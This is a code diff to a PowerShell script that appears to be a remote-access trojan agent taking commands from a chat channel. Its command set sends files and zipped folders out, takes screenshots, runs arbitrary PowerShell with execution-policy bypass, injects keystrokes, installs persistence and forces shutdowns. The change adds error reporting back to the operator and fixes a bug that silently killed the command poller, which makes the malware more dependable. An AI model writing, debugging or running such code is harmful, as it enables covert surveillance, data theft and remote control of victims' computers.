@@ -342,33 +342,43 @@ while ($true) {
             $sp   = $body.IndexOf(' ')
             $verb = if ($sp -lt 0) { $body.Substring(1) } else { $body.Substring(1, $sp - 1) }
             $arg  = if ($sp -lt 0) { '' } else { $body.Substring($sp + 1).Trim() }
+            $verb = $verb.ToLower()
 
-            switch ($verb.ToLower()) {
-                'select' {
-                    $Target = $arg
-                    if ((Test-MyTarget $arg) -and $arg -ne 'all') { Send-Msg "[$Id] selected" }
-                }
-                'status' { Send-Msg (Fence (Get-StatusLine)) }
-                'help'   { Send-Msg (Fence "!status  who is online`n!select <id|all>  target`n!ls [path]  !get <file>  !zip <path>`n!find <glob> [root]  !ss`n!cmd <ps>  !type <text>  !key win+r`n!persist  !off  !reboot  !exit") }
-                default {
-                    if (-not (Test-MyTarget $Target)) { break }
-                    switch ($verb.ToLower()) {
-                        'ls'    { Send-Msg (Fence (Get-Ls $arg)) }
-                        'get'   { $r = Get-File $arg; if ($r) { Send-Msg $r } }
-                        'zip'   { $r = Send-Zip $arg; if ($r) { Send-Msg $r } }
-                        'find'  { $p = $arg.Split(' ', 2); Send-Msg (Fence (Get-Find $p[0] $(if ($p.Count -gt 1) { $p[1] } else { '' }))) }
-                        'ss'    { Shot }
-                        'info'  { Send-Msg (Fence (Get-Card)) }
-                        'cmd'   { $o = & powershell -nop -ep bypass -c $arg 2>&1 | Out-String; Send-Msg (Fence $o) }
-                        'type'  { Send-Text $arg }
-                        'key'   { Send-Combo $arg }
-                        'persist' { Install-Persist; Send-Msg "[$Id] persist: ok" }
-                        'off'   { Send-Msg "[$Id] shutting down"; shutdown /s /t 3 /f | Out-Null }
-                        'reboot'{ Send-Msg "[$Id] rebooting"; shutdown /r /t 3 /f | Out-Null }
-                        'exit'  { Send-Msg "[$Id] bye"; exit }
-                        default { Send-Msg "[$Id] unknown: $verb" }
+            # A throw used to fall into the outer catch and leave the channel
+            # silent, which made every failing command look like a dead agent.
+            try {
+                switch ($verb) {
+                    'select' {
+                        $Target = $arg
+                        if ((Test-MyTarget $arg) -and $arg -ne 'all') { Send-Msg "[$Id] selected" }
+                    }
+                    'status' { Send-Msg (Fence (Get-StatusLine)) }
+                    'help'   { Send-Msg (Fence "!status  who is online`n!select <id|all>  target`n!ls [path]  !get <file>  !zip <path>`n!find <glob> [root]  !ss`n!cmd <ps>  !type <text>  !key win+r`n!persist  !off  !reboot  !exit") }
+                    default {
+                        # Guard with an if: `break` inside a switch also leaves the
+                        # enclosing while loop, which silently killed the poller.
+                        if (Test-MyTarget $Target) {
+                            switch ($verb) {
+                                'ls'    { Send-Msg (Fence (Get-Ls $arg)) }
+                                'get'   { $r = Get-File $arg; if ($r) { Send-Msg $r } }
+                                'zip'   { $r = Send-Zip $arg; if ($r) { Send-Msg $r } }
+                                'find'  { $p = $arg.Split(' ', 2); Send-Msg (Fence (Get-Find $p[0] $(if ($p.Count -gt 1) { $p[1] } else { '' }))) }
+                                'ss'    { Shot }
+                                'info'  { Send-Msg (Fence (Get-Card)) }
+                                'cmd'   { $o = & powershell -nop -ep bypass -c $arg 2>&1 | Out-String; Send-Msg (Fence $o) }
+                                'type'  { Send-Text $arg }
+                                'key'   { Send-Combo $arg }
+                                'persist' { Install-Persist; Send-Msg "[$Id] persist: ok" }
+                                'off'   { Send-Msg "[$Id] shutting down"; shutdown /s /t 3 /f | Out-Null }
+                                'reboot'{ Send-Msg "[$Id] rebooting"; shutdown /r /t 3 /f | Out-Null }
+                                'exit'  { Send-Msg "[$Id] bye"; exit }
+                                default { Send-Msg "[$Id] unknown: $verb" }
+                            }
+                        }
                     }
                 }
+            } catch {
+                Send-Msg ("[$Id] !$verb failed: " + $_.Exception.GetBaseException().Message)
             }
         }
     } catch {
